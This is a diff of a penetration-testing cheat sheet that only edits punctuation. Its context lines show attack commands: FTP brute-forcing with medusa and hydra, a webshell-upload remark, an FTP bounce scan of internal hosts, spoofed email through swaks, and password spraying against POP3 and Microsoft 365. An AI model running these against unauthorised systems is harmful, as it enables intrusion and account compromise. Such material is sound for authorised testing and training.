@@ -33,7 +33,7 @@ medusa -u fiona -P rockyou.txt -h TARGET -M ftp   # or: hydra -l fiona -P rockyo
 # writable root + a web root served from it = upload a webshell
 ```
 
-**FTP bounce** — abuse a reachable FTP server's `PORT` command to scan a host you cannot reach directly, using the FTP box as a proxy:
+**FTP bounce**: abuse a reachable FTP server's `PORT` command to scan a host you cannot reach directly, using the FTP box as a proxy:
 
 ```bash
 nmap -Pn -v -n -b anonymous:password@FTP_PROXY -p80 INTERNAL_TARGET
@@ -82,7 +82,7 @@ nsupdate                                      # dynamic updates: add a record if
 
 ## Email (25/110/143/465/587/993/995)
 
-Check the `MX` record first — it tells you whether mail is cloud (Outlook/Google) or a custom server, which decides the whole approach:
+Check the `MX` record first; it tells you whether mail is cloud (Outlook/Google) or a custom server, which decides the whole approach:
 
 ```bash
 host -t MX DOMAIN                                    # outlook.com / google = cloud; else custom
@@ -93,7 +93,7 @@ swaks --from notifications@DOMAIN --to staff@DOMAIN --server TARGET --body "surv
 hydra -L users.txt -p 'Company01!' pop3://TARGET     # spray a found password (also smtp/imap)
 ```
 
-Cloud mail (Microsoft 365) is enumerated and sprayed with service-aware tools, not Hydra — `o365spray` validates the tenant, enumerates users, then sprays with lockout safety; `MailSniper` does OWA/EWS:
+Cloud mail (Microsoft 365) is enumerated and sprayed with service-aware tools, not Hydra: `o365spray` validates the tenant, enumerates users, then sprays with lockout safety; `MailSniper` does OWA/EWS:
 
 ```bash
 o365spray --validate --domain DOMAIN
